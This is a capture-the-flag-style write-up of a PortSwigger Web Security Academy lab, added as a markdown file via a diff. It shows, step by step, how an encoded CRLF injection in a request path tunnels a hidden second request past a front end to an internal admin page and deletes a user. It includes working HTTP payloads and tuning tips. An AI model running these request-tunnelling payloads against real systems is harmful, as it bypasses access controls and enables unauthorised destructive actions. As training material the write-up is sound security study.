@@ -1,0 +1,75 @@
+---
+title: "Day 8: CRLF-powered request tunnelling"
+description: "12 Days of Swigmas Day 8: a PATH CRLF injection tunnels a second request to the internal /internal admin page, and a nested delete with Connection: close removes krampus."
+date: "2026-12-24"
+published: true
+---
+
+# Day 8: CRLF-powered request tunnelling
+
+[12 Days of Swigmas](https://portswigger.net/burp/swigmas)
+
+**Skill:** `crlf-powered-request-tunnelling`
+**Goal:** Delete the user `krampus`
+**Solved instance:** `0a6d00450441e18c8228b0ac00f40080.h1-web-security-academy.net`
+
+## Outcome
+
+Solved by turning a `PATH` CRLF-injection primitive on `/post` into a request-tunnelling gadget. The tunnelled request reached the internal `/internal` admin page, which is otherwise blocked by the front end, and the final `GET /internal/delete?username=krampus` removed the user. Re-reading `/internal` showed only `carlos`, and the lab header switched to Solved.
+
+## Finding summary
+
+| Field | Result |
+| --- | --- |
+| Injection point | `PATH` sink on `/post` (encoded CRLF in the request target) |
+| Technique | CRLF-powered request tunnelling |
+| Protected page | `/internal` (direct access returns `403 Forbidden`) |
+| Delete endpoint | `/internal/delete?username=krampus` |
+| Important detail | Nested delete request needed `Connection: close`; otherwise the first tunnelled request returned `302 Location: /internal` but did not delete the user |
+
+## 1. Confirm the CRLF injection
+
+The path segment is decoded downstream, allowing injected request headers. A minimal proof uses the `Expect` header:
+
+```http
+GET /post%20HTTP/1.1%0d%0aExpect%3a%20notright%0d%0aX%3a%20x?postId=1 HTTP/1.1
+Host: <HOST>
+Connection: keep-alive
+```
+
+The back end decoded `%0d%0a` and returned `417 Expectation Failed`, confirming the CRLF injection.
+
+## 2. Reach the internal admin page
+
+Direct requests to `/internal` return `403 Forbidden`. By injecting a complete second HTTP request into the request target, the front end still sees the outer `/post` request while the back end processes the tunnelled `/internal` request:
+
+```http
+GET /post%20HTTP/1.1%0d%0aHost:%20<HOST>%0d%0a%0d%0aGET%20/internal%20HTTP/1.1%0d%0aX:%20x?postId=1 HTTP/1.1
+Host: <HOST>
+Connection: keep-alive
+```
+
+Two responses came back. The second was `200 OK` and listed the users `carlos` and `krampus`, including the link:
+
+```text
+/internal/delete?username=krampus
+```
+
+## 3. Delete krampus through the tunnel
+
+The first tunnelled delete attempt returned `302 Location: /internal` but did not remove `krampus`. Adding `Connection: close` to the nested request made the deletion take effect:
+
+```http
+GET /post%20HTTP/1.1%0d%0aHost:%20<HOST>%0d%0a%0d%0aGET%20/internal/delete?username=krampus%20HTTP/1.1%0d%0aConnection:%20close%0d%0aX:%20x?postId=1 HTTP/1.1
+Host: <HOST>
+Connection: keep-alive
+```
+
+A follow-up tunnelled request to `/internal` showed only `carlos`, and the lab status changed to Solved.
+
+## Troubleshooting notes
+
+- Maintain the exact percent-encoded CRLF sequences (`%0d%0a`) and the double CRLF separating the injected request line and headers from the outer request.
+- Keep the outer request using `Connection: keep-alive` so the tunnelled request can be parsed and answered.
+- Include `Connection: close` on the nested delete request. Without it the delete endpoint returned a redirect without performing the deletion.
+- A previous instance (`0ac700e8...`) was returning `504`, so the payload was re-applied to the replacement instance `0a6d0045...`.
